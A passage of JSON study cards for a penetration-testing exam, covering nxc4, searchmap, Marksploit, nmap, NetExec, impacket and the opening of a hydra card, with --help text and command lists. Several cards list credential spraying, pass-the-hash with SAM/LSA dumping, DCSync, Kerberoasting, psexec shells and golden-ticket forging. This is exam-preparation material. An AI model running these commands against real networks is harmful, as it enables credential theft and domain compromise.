+  "objective": "Know this tool's flags well enough to use it without reading the help on the day: the manual below is its own --help, captured on this Kali; the commands are the ones that come up on the exam.",
+  "manual": "usage: nxc4 [-h] [--max-hosts MAX_HOSTS] [-u USER] [-p PASSWORD] [-H HASH]\n            [-k] [--full] [--scripts] [--timing {0,1,2,3,4,5}]\n            [--nmap-args ARGS] [--xml FILE] [--nmap-xml-out FILE]\n            [--protocols LIST] [-w WORKERS] [--quick] [--deep]\n            [--loot-dir DIR] [--next] [--script FILE] [--creds-file FILE]\n            [-o FILE] [-v] [--no-color] [--debug]\n            target\n\nnxc4 4.0 — nmap recon → nxc intel → suggested next commands\n\npositional arguments:\n  target                IP, hostname, CIDR, 1.2.3.4-20 range, or file of\n                        targets\n\noptions:\n  -h, --help            show this help message and exit\n\nTARGET:\n  --max-hosts MAX_HOSTS\n                        max hosts to expand from CIDR (default 1024)\n\nCREDENTIALS  (all optional — omit for pure recon):\n  -u, --user USER       username\n  -p, --password PASSWORD\n                        password\n  -H, --hash HASH       NTLM hash for pass-the-hash\n  -k, --kerberos        use Kerberos ccache ($KRB5CCNAME)\n\nSTAGE 1 — nmap:\n  --full                scan all 65535 ports (-p-) instead of top 1000\n  --scripts             also run safe NSE (SMB signing/relay + OS discovery).\n                        Off by default — stage 1 is pure discovery (-sV only).\n  --timing {0,1,2,3,4,5}\n                        nmap -T timing template (default 4)\n  --nmap-args ARGS      raw nmap args, overrides the above. Use = form:\n                        --nmap-args='-p- -Pn'\n  --xml FILE            skip scanning; ingest an existing nmap -oX file\n  --nmap-xml-out FILE   where to write the nmap XML (default: next to the log)\n\nSTAGE 2/3 — nxc:\n  --protocols LIST      comma-separated subset (default all):\n                        smb,ldap,winrm,wmi,rdp,mssql,ssh,ftp,vnc,nfs\n  -w, --workers WORKERS\n                        parallel nxc calls per host (default 8)\n  --quick               auth check only — skip the enumeration modules (stage\n                        3)\n  --deep                also run slower modules (spider_plus share crawl)\n  --loot-dir DIR        where to drop roast hashes etc. (default ./nxc4-loot)\n\nOUTPUT:\n  --next                print the full suggested next-command blocks per host\n                        (off by default — the one-line HINTs always show)\n  --script FILE         write suggested commands to a runnable bash script\n  --creds-file FILE     append valid creds as TSV\n  -o, --output FILE     nxc log path\n  -v, --verbose         show failures too\n  --no-color\n  --debug\n\nEXAMPLES\n\n  Single host with creds:\n    nxc4.py 192.168.129.95 -u admin -p 'Passw0rd!'\n\n  Whole lab, one credential, write a followup script:\n    nxc4.py targets.txt -u Eric.Wallows -p 'EricLikesRunning800' --script go.sh\n\n  No credentials — pure recon + anonymous checks:\n    nxc4.py 192.168.129.0/24",
+  "commands": [
+   {
+    "cmd": "nxc4 $IP",
+    "explanation": "Pure recon plus the anonymous and null checks, no credential"
+   },
+   {
+    "cmd": "nxc4 $IP -u '<USER>' -p '<PASS>'",
+    "explanation": "One credential: auth check per protocol, then the enumeration modules"
+   },
+   {
+    "cmd": "nxc4 targets.txt -u '<USER>' -p '<PASS>' --script go.sh",
+    "explanation": "The whole set, with a runnable script of every suggested next command"
+   },
+   {
+    "cmd": "nxc4 --xml scans/targeted.xml $IP -u '<USER>' -p '<PASS>'",
+    "explanation": "Reuse the scan you already have instead of scanning again"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "nxc4 $IP --full",
+    "explanation": "All 65535 ports in stage one"
+   },
+   {
+    "cmd": "nxc4 $IP -u '<USER>' -p '<PASS>' --quick",
+    "explanation": "Auth check only, skip the modules"
+   },
+   {
+    "cmd": "nxc4 $IP -u '<USER>' -p '<PASS>' --deep",
+    "explanation": "Add the slow modules: spider_plus share crawl"
+   },
+   {
+    "cmd": "nxc4 $IP -u '<USER>' -H '<NTHASH>' --next",
+    "explanation": "Pass the hash and print the full next-command blocks per host"
+   },
+   {
+    "cmd": "nxc4 $SUBNET --protocols smb,ldap,winrm -w 4",
+    "explanation": "A subset of protocols with fewer parallel calls on a fragile network"
+   },
+   {
+    "cmd": "nxc4 $IP -u '<USER>' -p '<PASS>' --loot-dir ./loot --creds-file creds.tsv",
+    "explanation": "Where roast hashes land, and valid pairs appended as TSV"
+   }
+  ],
+  "decision": [
+   {
+    "set": "done",
+    "when": "You know the ten commands on this card by heart - mark it and move on."
+   },
+   {
+    "set": "done_none",
+    "when": "This tool is not on your exam Kali - COMPLETE; use the alternative the card names."
+   },
+   {
+    "set": "review",
+    "when": "A flag here fails against the real target - check the manual section above, note the fix on the card, and come back."
+   }
+  ],
+  "seeAlso": [],
+  "links": [],
+  "tools": [],
+  "install": "Not a Kali package: on this box via ~/.local/bin/nxc4.",
+  "mine": true
+ },
+ {
+  "id": "v4-tool-searchmap",
+  "phase": "Reference: Tools",
+  "kind": "reference",
+  "env": "kali",
+  "title": "searchmap — version to CVE to exploit, with evidence",
+  "description": "Takes an nmap scan, fingerprints the real product behind each web port, pulls CVEs from NVD and checks each one against the detected version (CONFIRMED / PROBABLE / POSSIBLE), adds EPSS, CISA KEV and Exploit-DB, prints default creds per product and a ranked attack surface. Never exploits. Exam profile by default.",
+  "objective": "Know this tool's flags well enough to use it without reading the help on the day: the manual below is its own --help, captured on this Kali; the commands are the ones that come up on the exam.",
+  "manual": "searchmap command-line interface.\n\nsearchmap <target>                 scan (exam profile, default)\nsearchmap <target> --cve           + nmap vuln NSE\nsearchmap <target> --deep-enum     + credentialed enum suggestions\nsearchmap <target> --profile lab   enable lab-only engines\nsearchmap --xml scan.xml           ingest an existing nmap -oX\nsearchmap cve CVE-2021-41773       look up one CVE\nsearchmap research \"Apache 2.4.49\" ad-hoc product research\nsearchmap doctor                   dependency / connectivity / policy check\nsearchmap update-db                refresh CISA KEV feed + caches\nsearchmap report scan.json --format html\nsearchmap --xml scan.xml --format atlas -o box.atlas.json   OSCP Atlas import (ports + top CVE per port)",
+  "commands": [
+   {
+    "cmd": "searchmap --xml scans/targeted.xml",
+    "explanation": "Ingest the scan you ran and correlate - no rescanning"
+   },
+   {
+    "cmd": "searchmap --xml scans/targeted.xml --format atlas -o scans/box.atlas.json",
+    "explanation": "The Atlas import: every port with product, top CVE, searchsploit line and default creds. Then Services panel > Import"
+   },
+   {
+    "cmd": "searchmap research 'Apache httpd 2.4.49'",
+    "explanation": "One product and version, no scan: the applicable CVEs with their evidence"
+   },
+   {
+    "cmd": "searchmap cve CVE-2021-41773",
+    "explanation": "One CVE in full: affected ranges, exploits, references"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "searchmap $IP",
+    "explanation": "Scan and correlate in one step when there is no scan yet"
+   },
+   {
+    "cmd": "searchmap $IP -v",
+    "explanation": "Medium and low findings and the raw nmap output too"
+   },
+   {
+    "cmd": "searchmap $IP --deep-enum",
+    "explanation": "Add the credentialed enumeration suggestions"
+   },
+   {
+    "cmd": "searchmap $IP --format html -o report.html",
+    "explanation": "An HTML report of everything, for the write-up"
+   },
+   {
+    "cmd": "searchmap doctor",
+    "explanation": "Dependencies, connectivity, policy - run this first if results look empty"
+   },
+   {
+    "cmd": "searchmap update-db",
+    "explanation": "Refresh the CISA KEV feed and caches - do it the morning of the exam so it works offline"
+   },
+   {
+    "cmd": "searchmap --xml scans/targeted.xml --profile lab --creds-test",
+    "explanation": "LAB ONLY: actively test default creds against web logins (wraps changeme). Refused in the exam profile"
+   }
+  ],
+  "decision": [
+   {
+    "set": "done",
+    "when": "You know the ten commands on this card by heart - mark it and move on."
+   },
+   {
+    "set": "done_none",
+    "when": "This tool is not on your exam Kali - COMPLETE; use the alternative the card names."
+   },
+   {
+    "set": "review",
+    "when": "A flag here fails against the real target - check the manual section above, note the fix on the card, and come back."
+   }
+  ],
+  "seeAlso": [
+   {
+    "id": "v3-recon-searchmap",
+    "title": "Research and review the findings",
+    "why": "where it sits in the workflow"
+   }
+  ],
+  "links": [],
+  "tools": [],
+  "install": "Not a Kali package: on this box via ~/.local/bin/searchmap from ~/searchmap.",
+  "mine": true
+ },
+ {
+  "id": "v4-tool-marksploit",
+  "phase": "Reference: Tools",
+  "kind": "reference",
+  "env": "kali",
+  "title": "Marksploit — the original nxc spray wrapper",
+  "description": "Credential spray and enumeration across SMB, SSH, LDAP, WinRM, RDP, WMI, MSSQL, FTP, VNC and NFS, with suggested follow-ups and an optional runnable script. nxc_plus is its fork and supersedes it; this is here for the My Methodology tab that still references it.",
+  "objective": "Know this tool's flags well enough to use it without reading the help on the day: the manual below is its own --help, captured on this Kali; the commands are the ones that come up on the exam.",
+  "manual": "usage: marksploit [-h] -t TARGET -u USER [-p PASS] [-H HASH] [-k]\n                  [--protocols LIST] [--no-port-probe] [--nmap] [--nmap-full]\n                  [--nmap-scripts] [--nmap-args ARGS] [--nmap-xml FILE]\n                  [--max-cidr-hosts N] [--timeout-skip] [--spray]\n                  [--spray-delay SECONDS] [-o FILE] [--creds-file FILE]\n                  [--json-output FILE] [-S FILE] [--script FILE] [--auto-enum]\n                  [-w N] [--target-workers N] [-q] [-v] [--no-color] [--debug]\n\nmarksploit — credential spray & enumeration wrapper around NetExec (nxc)\nSurfaces hits with suggested follow-up commands. Enumeration only — never exploits.\n\noptions:\n  -h, --help            show this help message and exit\n\nTARGET:\n  -t, --target TARGET   IP, hostname, CIDR, or file of targets (one per line).\n\nCREDENTIALS:\n  -u, --user USER       Username or file of usernames.\n  -p, --password PASS   Password or file of passwords.\n  -H, --hash HASH       NTLM hash (LM:NT or NT-only). File of hashes also\n                        accepted.\n  -k, --kerberos        Use Kerberos ticket cache ($KRB5CCNAME). Cannot mix\n                        with -p/-H.\n\nPROTOCOLS:\n  --protocols LIST      Comma-separated subset to test. Default: all. Valid:\n                        smb,ssh,ldap,ftp,wmi,winrm,rdp,vnc,mssql,nfs\n  --no-port-probe       Skip TCP port probe — test all selected protocols\n                        regardless.\n  --nmap                Stage 1: use 'nmap -sV' service discovery instead of\n                        the socket probe. Finds services on non-standard ports\n                        and feeds richer suggestions. Falls back to socket\n                        probe if nmap is missing.\n  --nmap-full           With --nmap, scan all 65535 ports (-p-) instead of\n                        top-1000. Slower.\n  --nmap-scripts        With --nmap, add safe NSE scripts (smb2-security-\n                        mode,smb-os-discovery,rdp-ntlm-info,ldap-rootdse,ftp-\n                        anon) for signing/OS/domain detection that sharpen\n                        suggestions.\n  --nmap-args ARGS      With --nmap, raw nmap argument string (overrides\n                        --nmap-full/--nmap-scripts/top-ports). You control the\n                        scan; tool parses the XML. Use the = form so leading\n                        dashes parse: --nmap-args='-p- -Pn'.\n  --nmap-xml FILE       Ingest an existing 'nmap -oX' file instead of\n                        scanning. Implies --nmap.\n  --max-cidr-hosts N    Max hosts to expand from a CIDR. Default: 1024.\n  --timeout-skip        If a host times out on one protocol, skip remaining\n                        protocols for that host immediately rather than\n                        waiting them out.\n\nSPRAY MODE  (lockout-safe AD spraying):\n  --spray               Enable spray mode: iterate credentials-first across\n                        all targets. One attempt per account per round — safe\n                        against lockout policies.\n  --spray-delay SECONDS\n                        Seconds to wait between spray rounds. Default: 30. Set\n                        0 for no delay (only safe on non-AD or permissive\n                        policy).\n\nOUTPUT:\n  -o, --output FILE     Path for the nxc raw log. Default: YYYY-MM-DD_HH-MM-\n                        SS.txt\n  --creds-file FILE     Append confirmed valid credentials to a TSV file.\n  --json-output FILE    Write full structured results to a JSON file.\n  -S, --save FILE       Save all formatted output to a plain-text file (ANSI\n                        stripped).\n  --script FILE         Write a ready-to-run bash script of all suggested\n                        commands. Script is chmod +x'd automatically.",
+  "commands": [
+   {
+    "cmd": "python3 /home/mark/Marksploit/Marksploit.py -t $IP -u '<USER>' -p '<PASS>'",
+    "explanation": "Single host, single credential"
+   },
+   {
+    "cmd": "python3 /home/mark/Marksploit/Marksploit.py -t $SUBNET -u '<USER>' -p '<PASS>'",
+    "explanation": "A range"
+   },
+   {
+    "cmd": "python3 /home/mark/Marksploit/Marksploit.py -t targets.txt -u users.txt -p passwords.txt",
+    "explanation": "Lists on both sides"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "nxc_plus -t $IP -u '<USER>' -p '<PASS>'",
+    "explanation": "The same job in the tool that replaced it"
+   }
+  ],
+  "decision": [
+   {
+    "set": "done",
+    "when": "You know the ten commands on this card by heart - mark it and move on."
+   },
+   {
+    "set": "done_none",
+    "when": "This tool is not on your exam Kali - COMPLETE; use the alternative the card names."
+   },
+   {
+    "set": "review",
+    "when": "A flag here fails against the real target - check the manual section above, note the fix on the card, and come back."
+   }
+  ],
+  "seeAlso": [],
+  "links": [],
+  "tools": [],
+  "install": "Not on PATH: run it by path from ~/Marksploit.",
+  "mine": true
+ },
+ {
+  "id": "v4-tool-nmap",
+  "phase": "Reference: Tools",
+  "kind": "reference",
+  "env": "kali",
+  "title": "nmap",
+  "description": "Port and service discovery. Full TCP first, then targeted scripts on what is open, UDP top 20 in parallel. The scan XML feeds searchmap and the Atlas import.",
+  "objective": "Know this tool's flags well enough to use it without reading the help on the day: the manual below is its own --help, captured on this Kali; the commands are the ones that come up on the exam.",
+  "manual": "Nmap 7.991 ( https://nmap.org )\nUsage: nmap [Scan Type(s)] [Options] {target specification}\nTARGET SPECIFICATION:\n  Can pass hostnames, IP addresses, networks, etc.\n  Ex: scanme.nmap.org, microsoft.com/24, 192.168.0.1; 10.0.0-255.1-254\n  -iL <inputfilename>: Input from list of hosts/networks\n  -iR <num hosts>: Choose random targets\n  --exclude <host1[,host2][,host3],...>: Exclude hosts/networks\n  --excludefile <exclude_file>: Exclude list from file\nHOST DISCOVERY:\n  -sL: List Scan - simply list targets to scan\n  -sn: Ping Scan - disable port scan\n  -Pn: Treat all hosts as online -- skip host discovery\n  -PS/PA/PU/PY[portlist]: TCP SYN, TCP ACK, UDP or SCTP discovery to given ports\n  -PE/PP/PM: ICMP echo, timestamp, and netmask request discovery probes\n  -PO[protocol list]: IP Protocol Ping\n  -n/-R: Never do DNS resolution/Always resolve [default: sometimes]\n  --dns-servers <serv1[,serv2],...>: Specify custom DNS servers\n  --system-dns: Use OS's DNS resolver\n  --traceroute: Trace hop path to each host\nSCAN TECHNIQUES:\n  -sS/sT/sA/sW/sM: TCP SYN/Connect()/ACK/Window/Maimon scans\n  -sU: UDP Scan\n  -sN/sF/sX: TCP Null, FIN, and Xmas scans\n  --scanflags <flags>: Customize TCP scan flags\n  -sI <zombie host[:probeport]>: Idle scan\n  -sY/sZ: SCTP INIT/COOKIE-ECHO scans\n  -sO: IP protocol scan\n  -b <FTP relay host>: FTP bounce scan\nPORT SPECIFICATION AND SCAN ORDER:\n  -p <port ranges>: Only scan specified ports\n    Ex: -p22; -p1-65535; -p U:53,111,137,T:21-25,80,139,8080,S:9\n  --exclude-ports <port ranges>: Exclude the specified ports from scanning\n  -F: Fast mode - Scan fewer ports than the default scan\n  -r: Scan ports sequentially - don't randomize\n  --top-ports <number>: Scan <number> most common ports\n  --port-ratio <ratio>: Scan ports more common than <ratio>\nSERVICE/VERSION DETECTION:\n  -sV: Probe open ports to determine service/version info\n  --version-intensity <level>: Set from 0 (light) to 9 (try all probes)\n  --version-light: Limit to most likely probes (intensity 2)\n  --version-all: Try every single probe (intensity 9)\n  --version-trace: Show detailed version scan activity (for debugging)\nSCRIPT SCAN:\n  -sC: equivalent to --script=default\n  --script=<Lua scripts>: <Lua scripts> is a comma separated list of\n           directories, script-files or script-categories\n  --script-args=<n1=v1,[n2=v2,...]>: provide arguments to scripts\n  --script-args-file=filename: provide NSE script args in a file\n  --script-trace: Show all data sent and received\n  --script-updatedb: Update the script database.\n  --script-help=<Lua scripts>: Show help about scripts.\n           <Lua scripts> is a comma-separated list of script-files or\n           script-categories.\nOS DETECTION:\n  -O: Enable OS detection\n  --osscan-limit: Limit OS detection to promising targets\n  --osscan-guess: Guess OS more aggressively\nTIMING AND PERFORMANCE:\n  Options which take <time> are in seconds, or append 'ms' (milliseconds),\n  's' (seconds), 'm' (minutes), or 'h' (hours) to the value (e.g. 30m).\n  -T<0-5>: Set timing template (higher is faster)\n  --min-hostgroup/max-hostgroup <size>: Parallel host scan group sizes\n  --min-parallelism/max-parallelism <numprobes>: Probe parallelization\n  --min-rtt-timeout/max-rtt-timeout/initial-rtt-timeout <time>: Specifies\n      probe round trip time.\n  --max-retries <tries>: Caps number of port scan probe retransmissions.\n  --host-timeout <time>: Give up on target after this long\n  --scan-delay/--max-scan-delay <time>: Adjust delay between probes\n  --min-rate <number>: Send packets no slower than <number> per second",
+  "commands": [
+   {
+    "cmd": "nmap -Pn -p- -T4 --reason -oA scans/alltcp $IP",
+    "explanation": "Every TCP port, the reason column, all three output formats"
+   },
+   {
+    "cmd": "nmap -Pn -sCV -p '<PORTS>' -oA scans/targeted $IP",
+    "explanation": "Versions and default scripts on the open ports only"
+   },
+   {
+    "cmd": "sudo nmap -Pn -sU --top-ports 20 --reason -oA scans/udp $IP",
+    "explanation": "UDP where SNMP and TFTP hide; run alongside the TCP scan"
+   },
+   {
+    "cmd": "nmap -Pn --script vuln -p '<PORTS>' $IP",
+    "explanation": "The NSE vuln category - allowed, unlike Nessus"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "nmap -sn 10.10.10.0/24 -oG sweep.txt && grep Up sweep.txt | cut -d' ' -f2",
+    "explanation": "Live hosts on a subnet"
+   },
+   {
+    "cmd": "nmap -Pn -p 445 --script smb-vuln-ms17-010 $IP",
+    "explanation": "One script by name"
+   },
+   {
+    "cmd": "nmap -Pn -sV --version-all -p '<PORTS>' $IP",
+    "explanation": "Harder version probes when the banner is thin"
+   },
+   {
+    "cmd": "nmap -Pn --script-help smb-enum-shares",
+    "explanation": "What a script does before running it"
+   },
+   {
+    "cmd": "grep -l Exploits /usr/share/nmap/scripts/*.nse",
+    "explanation": "Which scripts exploit rather than detect"
+   },
+   {
+    "cmd": "xsltproc scans/targeted.xml -o scans/targeted.html",
+    "explanation": "A readable report from the XML"
+   }
+  ],
+  "decision": [
+   {
+    "set": "done",
+    "when": "You know the ten commands on this card by heart - mark it and move on."
+   },
+   {
+    "set": "done_none",
+    "when": "This tool is not on your exam Kali - COMPLETE; use the alternative the card names."
+   },
+   {
+    "set": "review",
+    "when": "A flag here fails against the real target - check the manual section above, note the fix on the card, and come back."
+   }
+  ],
+  "seeAlso": [],
+  "links": [],
+  "tools": [],
+  "mine": false
+ },
+ {
+  "id": "v4-tool-nxc",
+  "phase": "Reference: Tools",
+  "kind": "reference",
+  "env": "kali",
+  "title": "nxc (NetExec)",
+  "description": "The Swiss army knife for Windows and AD over smb, ldap, winrm, wmi, rdp, mssql, ssh, ftp, vnc, nfs. [+] is a valid login, (Pwn3d!) is admin. --local-auth for local accounts; -d for domain accounts.",
+  "objective": "Know this tool's flags well enough to use it without reading the help on the day: the manual below is its own --help, captured on this Kali; the commands are the ones that come up on the exam.",
+  "manual": "usage: nxc smb [-h] [--version] [-t THREADS] [--timeout TIMEOUT]\n               [--jitter INTERVAL] [--no-progress] [--log LOG] [--verbose |\n               --debug] [-6] [--dns-server DNS_SERVER] [--dns-tcp]\n               [--dns-timeout DNS_TIMEOUT] [-u USERNAME [USERNAME ...]]\n               [-p PASSWORD [PASSWORD ...]] [-id CRED_ID [CRED_ID ...]]\n               [--ignore-pw-decoding] [--no-bruteforce]\n               [--continue-on-success] [--gfail-limit LIMIT]\n               [--ufail-limit LIMIT] [--fail-limit LIMIT] [-k] [--use-kcache]\n               [--aesKey AESKEY [AESKEY ...]] [--kdcHost KDCHOST]\n               [--pfx-cert PFXCERT] [--pfx-base64 PFXB64] [--pfx-pass PFXPASS]\n               [--pem-cert PEMCERT] [--pem-key PEMKEY] [-M MODULE]\n               [-o MODULE_OPTION [MODULE_OPTION ...]] [-L [LIST_MODULES]]\n               [--options] [-H HASH [HASH ...]] [--delegate DELEGATE]\n               [--delegate-spn DELEGATE_SPN] [--generate-st GENERATE_ST]\n               [--self] [-d DOMAIN | --local-auth] [--port PORT]\n               [--share SHARE] [--smb-server-port SMB_SERVER_PORT]\n               [--no-smbv1] [--no-admin-check] [--gen-relay-list OUTPUT_FILE]\n               [--smb-timeout SMB_TIMEOUT] [--laps [LAPS]]\n               [--generate-hosts-file GENERATE_HOSTS_FILE]\n               [--generate-krb5-file GENERATE_KRB5_FILE]\n               [--generate-tgt GENERATE_TGT] [--sam [{regdump,secdump}]]\n               [--lsa [{regdump,secdump}]] [--ntds [{vss,drsuapi}]]\n               [--kerberos-keys] [--history | --enabled] [--user USERNTDS]\n               [--dpapi [{nosystem,cookies} ...]] [--sccm [{wmi,disk}]]\n               [--mkfile MKFILE] [--pvk PVK]\n               [--list-snapshots [LIST_SNAPSHOTS]] [--shares [SHARES]]\n               [--exclude-shares EXCLUDE_SHARES [EXCLUDE_SHARES ...]]\n               [--dir [DIR]] [--interfaces] [--no-write-check]\n               [--filter-shares FILTER_SHARES [FILTER_SHARES ...]] [--disks]\n               [--users [USER ...]] [--users-export USERS_EXPORT]\n               [--groups [GROUP]] [--local-groups [GROUP]]\n               [--computers [COMPUTER]] [--pass-pol] [--rid-brute [MAX_RID]]\n               [--smb-sessions] [--reg-sessions [REG_SESSIONS]]\n               [--loggedon-users [LOGGEDON_USERS]]\n               [--loggedon-users-filter LOGGEDON_USERS_FILTER]\n               [--qwinsta [QWINSTA]] [--tasklist [TASKLIST]]\n               [--taskkill TASKKILL] [--wmi-query QUERY]\n               [--wmi-namespace NAMESPACE] [--spider SHARE]\n               [--spider-folder FOLDER] [--content] [--exclude-dirs DIR_LIST]\n               [--depth DEPTH] [--only-files] [--silent]\n               [--pattern PATTERN [PATTERN ...] | --regex REGEX [REGEX ...]]\n               [--put-file FILE FILE] [--get-file FILE FILE] [--append-host]\n               [--exec-method {wmiexec,mmcexec,smbexec,atexec}]\n               [--dcom-timeout DCOM_TIMEOUT]\n               [--get-output-tries GET_OUTPUT_TRIES] [--codec CODEC]\n               [--no-output] [-x COMMAND | -X PS_COMMAND] [--obfs]\n               [--amsi-bypass FILE] [--clear-obfscripts] [--force-ps32]\n               [--no-encode]\n               target [target ...]\n\npositional arguments:\n  target                the target IP(s), range(s), CIDR(s), hostname(s),\n                        FQDN(s), file(s) containing a list of targets, NMap\n                        XML or .Nessus file(s)\n\noptions:\n  -h, --help            show this help message and exit\n  -H, --hash HASH [HASH ...]\n                        NTLM hash(es) or file(s) containing NTLM hashes\n  --delegate DELEGATE   Impersonate user with S4U2Self + S4U2Proxy\n  --delegate-spn DELEGATE_SPN\n                        SPN to use for S4U2Proxy, if not specified the SPN\n                        used will be cifs/<target>\n  --generate-st GENERATE_ST\n                        Store the S4U Service Ticket in the specified file\n  --self                Only do S4U2Self, no S4U2Proxy (use with delegate)\n  -d, --domain DOMAIN   domain to authenticate to\n  --local-auth          authenticate locally to each target\n  --port PORT           SMB port (default: 445)\n  --share SHARE         specify a share (default: C$)",
+  "commands": [
+   {
+    "cmd": "nxc smb $IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>'",
+    "explanation": "Valid? Admin? The one-line answer"
+   },
+   {
+    "cmd": "nxc smb $SUBNET -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --continue-on-success",
+    "explanation": "Spray one credential across the set and keep going after a hit"
+   },
+   {
+    "cmd": "nxc smb $IP -u '<USER>' -H '<NTHASH>' --local-auth --sam --lsa",
+    "explanation": "Pass the hash as a local account and dump SAM and LSA"
+   },
+   {
+    "cmd": "nxc smb $IP -u '' -p '' --shares --users --pass-pol",
+    "explanation": "Null session: shares, users, password policy"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "nxc smb $IP -u guest -p '' --rid-brute",
+    "explanation": "Usernames by RID cycling with the guest account"
+   },
+   {
+    "cmd": "nxc smb $IP -u '<USER>' -p '<PASS>' -M spider_plus",
+    "explanation": "Index every readable share"
+   },
+   {
+    "cmd": "nxc winrm $IP -u users.txt -p '<PASS>' --continue-on-success",
+    "explanation": "Who can log in over WinRM"
+   },
+   {
+    "cmd": "nxc ldap $DC_IP -u '<USER>' -p '<PASS>' --kerberoasting kerb.txt --asreproast asrep.txt",
+    "explanation": "Both roasts in one line"
+   },
+   {
+    "cmd": "nxc mssql $IP -u '<USER>' -p '<PASS>' --local-auth -x whoami",
+    "explanation": "Command execution through MSSQL"
+   },
+   {
+    "cmd": "nxc smb $SUBNET -u '' -p '' --generate-hosts-file hosts",
+    "explanation": "Build /etc/hosts entries for the whole set"
+   }
+  ],
+  "decision": [
+   {
+    "set": "done",
+    "when": "You know the ten commands on this card by heart - mark it and move on."
+   },
+   {
+    "set": "done_none",
+    "when": "This tool is not on your exam Kali - COMPLETE; use the alternative the card names."
+   },
+   {
+    "set": "review",
+    "when": "A flag here fails against the real target - check the manual section above, note the fix on the card, and come back."
+   }
+  ],
+  "seeAlso": [],
+  "links": [],
+  "tools": [],
+  "mine": false
+ },
+ {
+  "id": "v4-tool-impacket",
+  "phase": "Reference: Tools",
+  "kind": "reference",
+  "env": "kali",
+  "title": "impacket — psexec, wmiexec, secretsdump, roasting",
+  "description": "The remote-execution and dumping suite. DOMAIN/user:pass@target for domain accounts, ./user for local accounts, -hashes :NT instead of a password everywhere.",
+  "objective": "Know this tool's flags well enough to use it without reading the help on the day: the manual below is its own --help, captured on this Kali; the commands are the ones that come up on the exam.",
+  "manual": "Impacket v0.13.1 - Copyright Fortra, LLC and its affiliated companies\n\nusage: psexec.py [-h] [-c pathname] [-path PATH] [-file FILE] [-ts] [-debug]\n                 [-codec CODEC] [-hashes LMHASH:NTHASH] [-no-pass] [-k]\n                 [-aesKey hex key] [-keytab KEYTAB] [-dc-ip ip address]\n                 [-target-ip ip address] [-port [destination port]]\n                 [-service-name service_name]\n                 [-remote-binary-name remote_binary_name]\n                 target [command ...]\n\nPSEXEC like functionality example using RemComSvc.\n\npositional arguments:\n  target                [[domain/]username[:password]@]<targetName or address>\n  command               command (or arguments if -c is used) to execute at the\n                        target (w/o path) - (default:cmd.exe)\n\noptions:\n  -h, --help            show this help message and exit\n  -c pathname           copy the filename for later execution, arguments are\n                        passed in the command option\n  -path PATH            path of the command to execute\n  -file FILE            alternative RemCom binary (be sure it doesn't require\n                        CRT)\n  -ts                   adds timestamp to every logging output\n  -debug                Turn DEBUG output ON\n  -codec CODEC          Sets encoding used (codec) from the target's output\n                        (default \"utf-8\"). If errors are detected, run\n                        chcp.com at the target, map the result with https://do\n                        cs.python.org/3/library/codecs.html#standard-encodings\n                        and then execute smbexec.py again with -codec and the\n                        corresponding codec\n\nauthentication:\n  -hashes LMHASH:NTHASH\n                        NTLM hashes, format is LMHASH:NTHASH\n  -no-pass              don't ask for password (useful for -k)\n  -k                    Use Kerberos authentication. Grabs credentials from\n                        ccache file (KRB5CCNAME) based on target parameters.\n                        If valid credentials cannot be found, it will use the\n                        ones specified in the command line\n  -aesKey hex key       AES key to use for Kerberos Authentication (128 or 256\n                        bits)\n  -keytab KEYTAB        Read keys for SPN from keytab file\n\nconnection:\n  -dc-ip ip address     IP Address of the domain controller. If omitted it\n                        will use the domain part (FQDN) specified in the\n                        target parameter\n  -target-ip ip address\n                        IP Address of the target machine. If omitted it will\n                        use whatever was specified as target. This is useful\n                        when target is the NetBIOS name and you cannot resolve\n                        it\n  -port [destination port]\n                        Destination port to connect to SMB Server\n  -service-name service_name\n                        The name of the service used to trigger the payload\n  -remote-binary-name remote_binary_name\n                        This will be the name of the executable uploaded on\n                        the target",
+  "commands": [
+   {
+    "cmd": "impacket-psexec '<DOMAIN>'/'<USER>':'<PASS>'@$IP",
+    "explanation": "SYSTEM shell when the account is local admin"
+   },
+   {
+    "cmd": "impacket-wmiexec '<DOMAIN>'/'<USER>'@$IP -hashes :'<NTHASH>'",
+    "explanation": "Quieter execution over WMI, with a hash"
+   },
+   {
+    "cmd": "impacket-secretsdump '<DOMAIN>'/'<USER>':'<PASS>'@$IP",
+    "explanation": "SAM, LSA secrets and DCC2 remotely; on a DC, every domain hash (DCSync)"
+   },
+   {
+    "cmd": "impacket-GetUserSPNs '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -request -outputfile kerb.txt",
+    "explanation": "Kerberoast every SPN account"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "impacket-GetNPUsers '<DOMAIN>'/ -dc-ip $DC_IP -usersfile users.txt -no-pass -format hashcat",
+    "explanation": "AS-REP roast without a credential"
+   },
+   {
+    "cmd": "impacket-secretsdump -sam sam.bak -system sys.bak -security sec.bak LOCAL",
+    "explanation": "Parse saved hives on Kali"
+   },
+   {
+    "cmd": "impacket-smbexec '<DOMAIN>'/'<USER>':'<PASS>'@$IP",
+    "explanation": "When psexec is caught: no binary written"
+   },
+   {
+    "cmd": "impacket-mssqlclient '<DOMAIN>'/'<USER>':'<PASS>'@$IP -windows-auth",
+    "explanation": "MSSQL session; enable_xp_cmdshell inside it"
+   },
+   {
+    "cmd": "impacket-lookupsid '<DOMAIN>'/'<USER>':'<PASS>'@$IP",
+    "explanation": "Domain SID and every RID - users and groups"
+   },
+   {
+    "cmd": "impacket-ticketer -nthash '<KRBTGT_HASH>' -domain-sid '<DOMAIN_SID>' -domain '<DOMAIN>' Administrator",
+    "explanation": "Golden ticket from the krbtgt hash"
+   }
+  ],
+  "decision": [
+   {
+    "set": "done",
+    "when": "You know the ten commands on this card by heart - mark it and move on."
+   },
+   {
+    "set": "done_none",
+    "when": "This tool is not on your exam Kali - COMPLETE; use the alternative the card names."
+   },
+   {
+    "set": "review",
+    "when": "A flag here fails against the real target - check the manual section above, note the fix on the card, and come back."
+   }
+  ],
+  "seeAlso": [],
+  "links": [],
+  "tools": [],
+  "mine": false
+ },
+ {
+  "id": "v4-tool-hydra",
+  "phase": "Reference: Tools",
+  "kind": "reference",
+  "env": "kali",
+  "title": "hydra",
+  "description": "Online password attacks against a service or a web form. Defaults first (-C combo list), one found password across users second (-L users -p), a wordlist last and only with real usernames.",
